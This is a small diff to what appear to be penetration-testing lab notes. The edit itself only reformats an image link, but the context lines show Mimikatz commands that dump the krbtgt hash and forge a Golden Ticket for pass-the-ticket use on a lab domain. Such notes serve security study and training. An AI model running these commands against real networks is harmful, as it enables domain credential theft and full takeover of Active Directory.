@@ -39,7 +39,7 @@ Hands-on:
 4. run : `lsadump::lsa /inject /name:krbtgt`
    store : Domain SID & NTLMv1 Hash
 
-![[Domain SID and NTLM hash.png]]
+![Domain SID and NTLM hash](Assets/Domain%20SID%20and%20NTLM%20hash.png)
 
 5. Generate the Golden Ticket... and pass it with Pass-The-Ticket
    run : `kerberos::golden /User:Administrator /domain:ECORP.local /sid: <domain-sid> /krbtgt:<ntlm-hash> /id:500 /ptt`
